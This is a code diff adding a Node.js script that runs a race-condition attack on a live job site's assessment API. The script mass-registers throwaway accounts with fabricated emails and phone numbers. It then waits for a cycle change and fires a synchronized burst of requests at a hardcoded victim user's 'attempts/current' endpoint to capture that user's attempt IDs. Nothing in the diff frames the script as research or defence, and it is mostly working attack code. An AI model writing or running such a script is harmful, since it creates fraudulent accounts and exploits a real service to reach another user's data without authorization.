@@ -1,0 +1,99 @@
+// swarm-race.mjs - runner shard for the amplified cross-user lazy-create race.
+// Creates ACCOUNTS throwaway sessions, waits for TARGET_TS, then fires one
+// cache-busted GET per session at main's attempts/current and prints the
+// distinct attemptIds. Usage: SHARD=1 TARGET_TS=<epoch s> node swarm-race.mjs
+import https from 'node:https';
+
+const RESMAN = 'https://www.naukri.com/cloudgateway-mynaukri/resman-aggregator-services/v0';
+const ASSESS = 'https://www.naukri.com/cloudgateway-ncjobseeker/fn-assessment-services/v0';
+const TARGET_USER = process.env.TARGET_USER || '352700066';
+const TARGET_TS = Number(process.env.TARGET_TS || '0');
+const ACCOUNTS = parseInt(process.env.ACCOUNTS || '20', 10);
+const SHARD = process.env.SHARD || '?';
+const FORCE = process.env.FORCE === '1';
+const TAG = `[shard-${SHARD}]`;
+const log = (...a) => console.log(TAG, ...a);
+
+const H309 = { 'Content-Type': 'application/json', appid: '309', systemid: '104' };
+const HC = { 'Content-Type': 'application/json', appid: '309', systemid: 'naukri-campus' };
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+const rnd = (a, b) => Math.floor(a + Math.random() * (b - a));
+
+function req(url, { method = 'GET', headers = {}, body, cookie = '' } = {}) {
+  return new Promise((resolve) => {
+    const u = new URL(url);
+    const h = { ...headers, ...(cookie ? { Cookie: cookie } : {}) };
+    let payload = null;
+    if (body) { payload = JSON.stringify(body); h['Content-Length'] = Buffer.byteLength(payload); }
+    const r = https.request({ hostname: u.hostname, path: u.pathname + u.search, method, headers: h, agent: false, timeout: 20000 }, (res) => {
+      let data = '';
+      res.on('data', (c) => (data += c));
+      res.on('end', () => resolve({ status: res.statusCode, text: data, setCookie: (res.headers['set-cookie'] || []).map((c) => c.split(';')[0]).join('; ') }));
+    });
+    r.on('error', (e) => resolve({ status: 'ERR', text: String(e).substring(0, 120), setCookie: '' }));
+    r.on('timeout', () => { r.destroy(); resolve({ status: 'TIMEOUT', text: '', setCookie: '' }); });
+    if (payload) r.write(payload);
+    r.end();
+  });
+}
+
+async function makeAccount() {
+  const tag = `${Date.now().toString().slice(-6)}${rnd(100, 999)}`;
+  const r = await req(`${RESMAN}/account`, {
+    method: 'POST', headers: H309,
+    body: { name: 'Cron User', email: `cron.${tag}${rnd(100, 999)}@gmail.com`, password: 'Campus@2027', mobile: `9${tag}${rnd(10, 99)}`.slice(0, 10), userType: 'fresher', cityId: '17', isFresher: true }
+  });
+  return r.setCookie || null;
+}
+
+// main's current cycle state, non-creating
+async function targetState(cookie) {
+  const r = await req(`${ASSESS}/quests/aiq26/users/${TARGET_USER}/overview`, { method: 'POST', headers: HC, cookie, body: {} });
+  try {
+    const j = JSON.parse(r.text);
+    return { cycle: j.questMeta?.ongoingCycle, lastCycle: j.lastAttemptStatus?.cycle, lastStatus: j.lastAttemptStatus?.status };
+  } catch (e) { return { cycle: null, lastCycle: null, lastStatus: null }; }
+}
+
+// 1. create the sessions
+const cookies = [];
+for (let i = 0; i < ACCOUNTS; i++) {
+  const ck = await makeAccount();
+  if (ck) cookies.push(ck);
+  if ((i + 1) % 5 === 0) log(`sessions ${cookies.length}/${i + 1}`);
+  await sleep(250);
+}
+log(`ready with ${cookies.length} sessions`);
+if (!cookies.length) process.exit(1);
+
+// 2. wait for the window start, then poll for the cycle flip
+const BASELINE = Number(process.env.BASELINE_CYCLE || '47');
+while (Date.now() < TARGET_TS * 1000) await sleep(Math.min(TARGET_TS * 1000 - Date.now(), 1000));
+
+// 3. window guard + flip poll (main must have no attempt for the new cycle)
+let st = await targetState(cookies[0]);
+log(`target cycle=${st.cycle} last=${st.lastCycle}/${st.lastStatus}`);
+if (!FORCE) {
+  const deadline = Date.now() + 10 * 60 * 1000;
+  while (!(Number(st.cycle) > BASELINE)) {
+    if (Date.now() > deadline) { log('NO FLIP - not firing'); process.exit(0); }
+    await sleep(2000);
+    st = await targetState(cookies[0]);
+  }
+  log(`FLIP detected cycle=${st.cycle} - firing`);
+  if (st.lastCycle && String(st.lastCycle) === String(st.cycle)) { log('WINDOW CLOSED (attempt already created) - firing anyway for the race'); }
+}
+
+// 4. one GET per session, all issued in the same tick
+const ts = Date.now();
+const results = await Promise.all(cookies.map((cookie, i) =>
+  req(`${ASSESS}/quests/aiq26/users/${TARGET_USER}/attempts/current?r=${SHARD}_${i}_${ts}_${rnd(1000, 999999)}`, { headers: HC, cookie })));
+const counts = {};
+for (const r of results) {
+  let j = null; try { j = JSON.parse(r.text); } catch (e) { /* non-JSON */ }
+  const id = j && (j.attemptId || (j.data && j.data.attemptId));
+  const key = id || `msg:${r.status}`;
+  counts[key] = (counts[key] || 0) + 1;
+  if (id) log(`ATTEMPT_ID=${id} cycle=${j.cycle}`);
+}
+log('BURST_SUMMARY ' + JSON.stringify(counts));
